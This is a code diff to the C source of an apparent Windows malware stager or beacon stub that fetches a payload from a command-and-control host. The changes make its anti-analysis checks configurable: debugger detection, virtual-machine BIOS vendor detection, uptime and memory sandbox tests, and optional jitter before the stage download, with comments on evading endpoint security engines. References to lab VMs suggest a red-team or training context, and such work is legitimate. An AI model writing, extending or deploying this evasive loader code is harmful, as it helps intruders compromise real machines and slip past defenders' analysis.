@@ -142,11 +142,32 @@ HMODULE GetNtdllBase() {
     return GetModuleHandleA("ntdll.dll");
 }
 
-// === ANTI-ANALYSIS ===
-BOOL anti_analysis() {
-    if (IsDebuggerPresent()) return TRUE;
+// === ANTI-ANALYSIS (runtime-configurable) ===
+// Compile-time defaults come from the build (AA_* env at gen_beacon time,
+// sourced from payload.json anti_analysis); each check can be toggled at
+// runtime per-run with the same-named environment variable set to 1.
+// Example: set AA_SKIP_BIOS=1&& stub.exe  (skips only the BIOS vendor check)
+#define AA_SKIP_DEBUGGER 0
+#define AA_SKIP_BIOS 0
+#define AA_SKIP_UPTIME 0
+#define AA_SKIP_RAM 0
+#define AA_JITTER_SLEEP 0
+static const char* AA_BIOS_TOKENS[] = { "VMWARE","VBOX","XEN","QEMU","INNOTEK", NULL };
 
-    // Escape hatch for lab VMs: LZ_ALLOW_VM=1 skips the BIOS vendor check
+static int aa_flag(const char* name, int deflt) {
+    char buf[8] = {0};
+    DWORD n = sizeof(buf);
+    if (RegGetValueA(HKEY_CURRENT_USER, "Environment", name, RRF_RT_REG_SZ, NULL, buf, &n) == ERROR_SUCCESS
+        || GetEnvironmentVariableA(name, buf, sizeof(buf)) > 0) {
+        return buf[0] == '1';
+    }
+    return deflt;
+}
+
+BOOL anti_analysis() {
+    if (!aa_flag("AA_SKIP_DEBUGGER", AA_SKIP_DEBUGGER) && IsDebuggerPresent()) return TRUE;
+
+    // Escape hatch for lab VMs: LZ_ALLOW_VM=1 skips every remaining check
     // (matches the loader escape so two-stage delivery works on gyms).
     char allowBuf[8] = {0};
     DWORD allowSize = sizeof(allowBuf);
@@ -155,24 +176,28 @@ BOOL anti_analysis() {
         if (allowBuf[0] == '1') return FALSE;
     }
 
-    HKEY hKey;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
-        char buffer[256];
-        DWORD size = sizeof(buffer);
-        if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "XEN")) {
-                RegCloseKey(hKey);
-                return TRUE;
+    if (!aa_flag("AA_SKIP_BIOS", AA_SKIP_BIOS)) {
+        HKEY hKey;
+        if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+            char buffer[256];
+            DWORD size = sizeof(buffer);
+            if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
+                for (int i = 0; AA_BIOS_TOKENS[i]; i++) {
+                    if (strstr(buffer, AA_BIOS_TOKENS[i])) {
+                        RegCloseKey(hKey);
+                        return TRUE;
+                    }
+                }
             }
+            RegCloseKey(hKey);
         }
-        RegCloseKey(hKey);
     }
 
-    if (GetTickCount() < 60000) return TRUE;
+    if (!aa_flag("AA_SKIP_UPTIME", AA_SKIP_UPTIME) && GetTickCount() < 60000) return TRUE;
 
     MEMORYSTATUSEX mem;
     mem.dwLength = sizeof(mem);
-    if (GlobalMemoryStatusEx(&mem) && mem.ullTotalPhys < 2ULL * 1024 * 1024 * 1024) return TRUE;
+    if (!aa_flag("AA_SKIP_RAM", AA_SKIP_RAM) && GlobalMemoryStatusEx(&mem) && mem.ullTotalPhys < 2ULL * 1024 * 1024 * 1024) return TRUE;
 
     return FALSE;
 }
@@ -195,6 +220,12 @@ BOOL base64_decode(LPCSTR input, DWORD input_len, BYTE** output, DWORD* output_l
 // WinHttp (not WinInet): WinInet is unsupported in session 0 services
 // (WinRM, scheduled tasks) and silently fails there. Session 0 safe.
 HGLOBAL download_payload() {
+#if AA_JITTER_SLEEP > 0
+    // Pre-fetch jitter is off by default: a sleeping stub before the stage
+    // fetch is a free kill window for endpoint engines. Set
+    // anti_analysis.pre_stage_jitter_sec in payload.json to re-enable.
+    Sleep(AA_JITTER_SLEEP * 1000);
+#endif
     wchar_t whost[256];
     size_t hostLen = strlen(C2_HOST_A);
     if (hostLen >= sizeof(whost) / sizeof(wchar_t)) return NULL;
